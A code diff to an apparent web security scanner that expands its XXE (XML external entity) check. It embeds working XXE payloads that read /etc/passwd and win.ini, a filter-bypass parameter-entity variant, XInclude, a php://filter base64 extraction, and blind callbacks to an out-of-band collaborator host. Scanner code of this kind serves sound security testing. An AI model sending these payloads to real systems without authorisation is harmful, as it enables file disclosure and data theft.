@@ -3117,38 +3117,73 @@ class ActiveAuditor:
 
     # -- XXE (XML external entity) — in-band file read + blind OAST -----------
     async def _xxe(self, ip: InsertionPoint, base: Response) -> list[WebFinding]:
-        """XXE is a per-ENDPOINT check (POST an XML body), not per-param — run once per URL. Sends
-        an external-entity that reads a local file (in-band) and, if OAST is wired, one that calls
-        back out-of-band (blind). Non-XML endpoints just echo/ignore the body -> no false positive."""
+        """XXE — per-ENDPOINT (POST an XML body), run once per URL. MANY vectors: classic external
+        entity + parameter-entity (naive-filter bypass) reading /etc/passwd and Windows win.ini,
+        php://filter base64 source/secret disclosure (decoded from the body), and XInclude (works when
+        the DOCTYPE is stripped) — each tried as application/xml AND text/xml; plus blind OOB (direct +
+        parameter-entity) when a collaborator is wired. Every in-band hit must be ABSENT from the
+        baseline, so a page that already shows passwd-like text can't become a false XXE."""
+        import base64 as _b64
         key = ip.base.url.split("#")[0]
         if key in self._xxe_seen:
             return []
         self._xxe_seen.add(key)
-        xml_headers = {**(ip.base.headers or {}), "Content-Type": "application/xml"}
-        inband = ('<?xml version="1.0" encoding="UTF-8"?>\n'
-                  '<!DOCTYPE data [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>\n'
-                  '<data>&xxe;</data>')
-        r = await self.client.send(Request(method="POST", url=ip.base.url,
-                                           headers=xml_headers, body=inband))
-        # base-page guard (like _lfi): only a NEW passwd/INI disclosure counts — a page that already
-        # shows such text (a tutorial, a CTF hint, a control panel) must not become a false XXE.
-        if r.status and _XXE_FILE_RE.search(r.text or "") and not _XXE_FILE_RE.search(base.text or ""):
-            return [WebFinding("xxe", "critical", ip.base.url, ip.name or "<xml-body>",
-                    "XXE: an external entity reading file:///etc/passwd was reflected in the response "
-                    "(in-band XML external entity injection).", "in-band", 0.9, verified=True)]
+        base_text = base.text or ""
+        pw_in_base = bool(_XXE_FILE_RE.search(base_text))
+
+        def _mkreq(body: str, ct: str) -> Request:
+            return Request(method="POST", url=ip.base.url,
+                           headers={**(ip.base.headers or {}), "Content-Type": ct}, body=body)
+
+        def _b64_leak(body: str) -> str:
+            for blob in re.findall(r'[A-Za-z0-9+/]{40,}={0,2}', body or ""):
+                try:
+                    d = _b64.b64decode(blob + "=" * (-len(blob) % 4)).decode("utf-8", "ignore")
+                except Exception:
+                    continue
+                if _XXE_FILE_RE.search(d) or "<?php" in d or "<?=" in d:
+                    return d
+            return ""
+
+        _WININI_RE = re.compile(r"\[extensions\]|\[fonts\]|\[mci extensions\]", re.I)
+        file_vectors = [
+            ('<?xml version="1.0"?><!DOCTYPE d [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><d>&xxe;</d>',
+             _XXE_FILE_RE, "file:///etc/passwd"),
+            ('<?xml version="1.0"?><!DOCTYPE d [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><d>&xxe;</d>',
+             _WININI_RE, "win.ini"),
+            ('<?xml version="1.0"?><!DOCTYPE d [<!ENTITY % p SYSTEM "file:///etc/passwd">'
+             '<!ENTITY x "start%p;end">]><d>&x;</d>', _XXE_FILE_RE, "parameter-entity"),
+            ('<?xml version="1.0"?><d xmlns:xi="http://www.w3.org/2001/XInclude">'
+             '<xi:include parse="text" href="file:///etc/passwd"/></d>', _XXE_FILE_RE, "xinclude"),
+        ]
+        php_vec = ('<?xml version="1.0"?><!DOCTYPE d [<!ENTITY xxe SYSTEM '
+                   '"php://filter/convert.base64-encode/resource=/etc/passwd">]><d>&xxe;</d>')
+        for ct in ("application/xml", "text/xml"):
+            for body, sig, label in file_vectors:
+                r = await self.client.send(_mkreq(body, ct))
+                if r.status and sig.search(r.text or "") and not sig.search(base_text):
+                    return [WebFinding("xxe", "critical", ip.base.url, ip.name or "<xml-body>",
+                            f"XXE ({label}, Content-Type {ct}): external-entity file read reflected in the "
+                            f"response, absent from baseline.", f"xxe-{label}", 0.92, verified=True)]
+            if not pw_in_base:
+                r = await self.client.send(_mkreq(php_vec, ct))
+                dec = _b64_leak(r.text or "") if r.status else ""
+                if dec:
+                    return [WebFinding("xxe", "critical", ip.base.url, ip.name or "<xml-body>",
+                            f"XXE via php://filter base64 (Content-Type {ct}): decoded file contents disclosed "
+                            f"({dec.strip().splitlines()[0][:70]!r}).", "xxe-php-filter", 0.92, verified=True)]
         if self.oob and hasattr(self.oob, "new_payload"):
             try:
                 token, cb = self.oob.new_payload()
                 host = cb.split("//", 1)[-1].rstrip("/")
-                blind = ('<?xml version="1.0" encoding="UTF-8"?>\n'
-                         f'<!DOCTYPE data [<!ENTITY xxe SYSTEM "http://{host}/xxe">]>\n'
-                         '<data>&xxe;</data>')
-                await self.client.send(Request(method="POST", url=ip.base.url,
-                                               headers=xml_headers, body=blind))
+                for blind in (
+                    f'<?xml version="1.0"?><!DOCTYPE d [<!ENTITY xxe SYSTEM "http://{host}/x">]><d>&xxe;</d>',
+                    f'<?xml version="1.0"?><!DOCTYPE d [<!ENTITY % p SYSTEM "http://{host}/e">%p;]><d>1</d>',
+                ):
+                    await self.client.send(_mkreq(blind, "application/xml"))
                 self._oast_pending.append((token, WebFinding(
                     "xxe", "critical", ip.base.url, ip.name or "<xml-body>",
-                    f"blind XXE: external-entity callback expected on token {token}.",
-                    "oast", 0.9, verified=True)))
+                    f"blind XXE: external-entity callback expected on token {token}.", "xxe-oast", 0.9, verified=True)))
             except Exception:
                 pass
         return []
